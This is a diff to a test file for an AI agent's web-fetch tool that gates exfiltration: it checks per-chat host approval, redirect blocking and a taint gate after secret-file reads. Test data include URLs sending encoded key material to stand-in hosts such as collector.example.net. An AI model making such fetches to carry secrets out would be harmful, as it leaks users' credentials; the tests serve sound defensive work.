@@ -18,7 +18,8 @@ import {
 import {
   clearConversationSecretState,
   markConversationReadSecret,
-} from '../../src/tools/exfilTaint';
+  exfilTaintTestStore,
+} from '../support/stateStores';
 import { makeWebFetchTool } from '../../src/tools/fetchTool';
 import type { ForgeConfig } from '../../src/config/types';
 
@@ -94,9 +95,7 @@ describe('what counts as a payload', () => {
     expect(ENCODED_RUN_LIMIT).toBe(64);
     expect(PAYLOAD_SEGMENT_LIMIT).toBe(512);
     const key = 'LS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWldr';
-    expect(encodedPayloadChars(urlOf(`https://collector.example.net/p?d=${key}`))).toBe(
-      key.length,
-    );
+    expect(encodedPayloadChars(urlOf(`https://collector.example.net/p?d=${key}`))).toBe(key.length);
     expect(encodedPayloadChars(urlOf(`https://example.com/?q=${'a'.repeat(63)}`))).toBe(0);
     expect(encodedPayloadChars(urlOf(`https://example.com/?q=${'a'.repeat(64)}`))).toBe(64);
     const long = 'AKIAIOSFODNN7EXAMPLE'.repeat(35);
@@ -107,7 +106,9 @@ describe('what counts as a payload', () => {
     expect(encodedPayloadChars(urlOf(`https://x.example.net/?d=${'ff00'.repeat(16)}`))).toBe(64);
     // Two ordinary parameters do not add up to a payload: neither is carrying
     // data, and a gate that fires on arithmetic is a gate that gets switched off.
-    expect(encodedPayloadChars(urlOf(`https://x.example.net/?a=${'b'.repeat(40)}&c=${'d'.repeat(40)}`))).toBe(0);
+    expect(
+      encodedPayloadChars(urlOf(`https://x.example.net/?a=${'b'.repeat(40)}&c=${'d'.repeat(40)}`)),
+    ).toBe(0);
   });
 });
 
@@ -256,6 +257,7 @@ describe('the hostname and the user info, which the path and query rule cannot s
       `https://${b64Label64}.collector.net/`,
       config(['collector.net']),
       'chat-31',
+      exfilTaintTestStore,
     );
     expect(card?.gateKind).toBe('taintGate');
     expect(card?.cardReason).toContain('**/.env');
@@ -318,12 +320,12 @@ describe('what a fetch needs before it runs', () => {
     expect(approved?.cardReason).toBeUndefined();
     expect(approved?.approvalKey).toBe('net:pypi.org');
     // Same host, different chat: the set is per chat, so a new chat asks again.
-    expect(fetchApprovalFor('https://pypi.org/project/httpx/', config([]), 'chat-3')?.cardReason).toBe(
-      'new host for this chat: pypi.org',
-    );
-    expect(fetchApprovalFor('https://pypi.org/project/httpx/', config([]), undefined)?.cardReason).toBe(
-      'new host for this chat: pypi.org',
-    );
+    expect(
+      fetchApprovalFor('https://pypi.org/project/httpx/', config([]), 'chat-3')?.cardReason,
+    ).toBe('new host for this chat: pypi.org');
+    expect(
+      fetchApprovalFor('https://pypi.org/project/httpx/', config([]), undefined)?.cardReason,
+    ).toBe('new host for this chat: pypi.org');
   });
 
   // Rule 4: an approved host is not a licence to send a payload. The attacker who
@@ -354,6 +356,7 @@ describe('what a fetch needs before it runs', () => {
       'https://docs.python.org/3/library/asyncio-task.html',
       config(['docs.python.org']),
       'chat-5',
+      exfilTaintTestStore,
     );
     expect(card?.dangerous).toBe(true);
     expect(card?.gateKind).toBe('taintGate');
@@ -366,6 +369,7 @@ describe('what a fetch needs before it runs', () => {
       `https://docs.python.org/?d=${'QUJD'.repeat(20)}`,
       config([]),
       'chat-5',
+      exfilTaintTestStore,
     );
     expect(payload?.gateKind).toBe('taintGate');
     expect(payload?.approvalKey).toBeUndefined();
@@ -428,7 +432,9 @@ describe('the redirect gate', () => {
     expect(blocked).toContain('docs.python.org, pypi.org, www.google.com');
     expect(blocked).not.toContain('other-chat.example.net');
     expect(blocked).toContain('To get another host approved');
-    expect(blocked).toContain('call web_fetch with https://collector.example.net/?d=secret directly');
+    expect(blocked).toContain(
+      'call web_fetch with https://collector.example.net/?d=secret directly',
+    );
     expect(gate(urlOf('https://www.google.com/search'))).toBeUndefined();
     markHostApproved('chat-12', 'collector.example.net');
     expect(gate(urlOf('https://collector.example.net/?d=secret'))).toBeUndefined();
@@ -454,7 +460,10 @@ describe('the redirect gate', () => {
   });
 
   it('caps the approved host list at ten and reports the remainder', () => {
-    const configured = Array.from({ length: 12 }, (_, index) => `host-${index.toString().padStart(2, '0')}.example`);
+    const configured = Array.from(
+      { length: 12 },
+      (_, index) => `host-${index.toString().padStart(2, '0')}.example`,
+    );
     markHostApproved('chat-12-cap', 'session.example');
     const blocked = redirectGate(config(configured), 'chat-12-cap')!(
       urlOf('https://new.example/path'),
@@ -481,7 +490,11 @@ describe('web_fetch carries the gate to the card and to the result', () => {
   const page = (body: string) => async () =>
     new Response(body, { headers: { 'content-type': 'text/html' } });
 
-  function tool(handlers: { lookup?: () => Promise<{ address: string; family: number }[]>; fetch?: () => Promise<Response>; hosts?: string[] }) {
+  function tool(handlers: {
+    lookup?: () => Promise<{ address: string; family: number }[]>;
+    fetch?: () => Promise<Response>;
+    hosts?: string[];
+  }) {
     return makeWebFetchTool({
       lookup: (handlers.lookup ?? publicLookup) as never,
       fetch: (handlers.fetch ?? page('<p>page</p>')) as never,
@@ -508,15 +521,24 @@ describe('web_fetch carries the gate to the card and to the result', () => {
   it('notes a new host in the result, then stops noting it for the rest of the chat', async () => {
     const fetchTool = tool({ fetch: page('<p>hello</p>') });
     const first = String(
-      await fetchTool.handler({ url: 'https://pypi.org/project/httpx/' }, { conversationId: 'fetch-21', beforeMutate: () => undefined } as never),
+      await fetchTool.handler({ url: 'https://pypi.org/project/httpx/' }, {
+        conversationId: 'fetch-21',
+        beforeMutate: () => undefined,
+      } as never),
     );
     expect(first).toContain('[host pypi.org was new to this chat; approved for the rest of it]');
     const second = String(
-      await fetchTool.handler({ url: 'https://pypi.org/project/numpy/' }, { conversationId: 'fetch-21', beforeMutate: () => undefined } as never),
+      await fetchTool.handler({ url: 'https://pypi.org/project/numpy/' }, {
+        conversationId: 'fetch-21',
+        beforeMutate: () => undefined,
+      } as never),
     );
     expect(second).not.toContain('was new to this chat');
     const otherChat = String(
-      await fetchTool.handler({ url: 'https://pypi.org/project/scipy/' }, { conversationId: 'fetch-22', beforeMutate: () => undefined } as never),
+      await fetchTool.handler({ url: 'https://pypi.org/project/scipy/' }, {
+        conversationId: 'fetch-22',
+        beforeMutate: () => undefined,
+      } as never),
     );
     expect(otherChat).toContain('was new to this chat');
     // The note sits above the fence, so a page still cannot close the fence and
@@ -527,10 +549,10 @@ describe('web_fetch carries the gate to the card and to the result', () => {
 
   it('does not note a host the owner listed', async () => {
     const out = String(
-      await tool({ hosts: ['pypi.org'] }).handler(
-        { url: 'https://pypi.org/project/httpx/' },
-        { conversationId: 'fetch-23', beforeMutate: () => undefined } as never,
-      ),
+      await tool({ hosts: ['pypi.org'] }).handler({ url: 'https://pypi.org/project/httpx/' }, {
+        conversationId: 'fetch-23',
+        beforeMutate: () => undefined,
+      } as never),
     );
     expect(out).not.toContain('was new to this chat');
   });
@@ -557,14 +579,11 @@ describe('web_fetch carries the gate to the card and to the result', () => {
       getConfig: () => config(['origin.example.test']),
     });
     const out = String(
-      await fetchTool.handler(
-        { url: 'https://origin.example.test/start' },
-        {
-          conversationId: 'fetch-24',
-          beforeMutate: () => undefined,
-          authorizeFetchRedirect: ask,
-        } as never,
-      ),
+      await fetchTool.handler({ url: 'https://origin.example.test/start' }, {
+        conversationId: 'fetch-24',
+        beforeMutate: () => undefined,
+        authorizeFetchRedirect: ask,
+      } as never),
     );
     expect(ask).toHaveBeenCalledExactlyOnceWith('https://collector.example.net/p?d=secret');
     expect(lookups).toEqual(['origin.example.test', 'collector.example.net']);
@@ -583,16 +602,19 @@ describe('web_fetch carries the gate to the card and to the result', () => {
       fetch: (async (url: string) => {
         fetches.push(url);
         return url.includes('start')
-          ? new Response(null, { status: 302, headers: { location: 'https://cdn.example.net/a.html' } })
+          ? new Response(null, {
+              status: 302,
+              headers: { location: 'https://cdn.example.net/a.html' },
+            })
           : new Response('<p>page</p>', { headers: { 'content-type': 'text/html' } });
       }) as never,
       getConfig: () => config(['origin.example.test', 'cdn.example.net']),
     });
     const out = String(
-      await fetchTool.handler(
-        { url: 'https://origin.example.test/start' },
-        { conversationId: 'fetch-25', beforeMutate: () => undefined } as never,
-      ),
+      await fetchTool.handler({ url: 'https://origin.example.test/start' }, {
+        conversationId: 'fetch-25',
+        beforeMutate: () => undefined,
+      } as never),
     );
     expect(fetches).toHaveLength(2);
     expect(out).toContain('page');
@@ -610,14 +632,11 @@ describe('web_fetch carries the gate to the card and to the result', () => {
       getConfig: () => config([]),
     });
 
-    await fetchTool.handler(
-      { url: 'https://same-host.example/start' },
-      {
-        conversationId: 'fetch-same-host',
-        beforeMutate: () => undefined,
-        authorizeFetchRedirect: ask,
-      } as never,
-    );
+    await fetchTool.handler({ url: 'https://same-host.example/start' }, {
+      conversationId: 'fetch-same-host',
+      beforeMutate: () => undefined,
+      authorizeFetchRedirect: ask,
+    } as never);
 
     expect(ask).not.toHaveBeenCalled();
   });
@@ -637,16 +656,12 @@ describe('web_fetch carries the gate to the card and to the result', () => {
       getConfig: () => config(['origin.example.test']),
     });
 
-    await fetchTool.handler(
-      { url: 'https://origin.example.test/start' },
-      {
-        conversationId: 'fetch-prior-approval',
-        beforeMutate: () => undefined,
-        authorizeFetchRedirect: ask,
-      } as never,
-    );
+    await fetchTool.handler({ url: 'https://origin.example.test/start' }, {
+      conversationId: 'fetch-prior-approval',
+      beforeMutate: () => undefined,
+      authorizeFetchRedirect: ask,
+    } as never);
 
     expect(ask).not.toHaveBeenCalled();
   });
-
 });
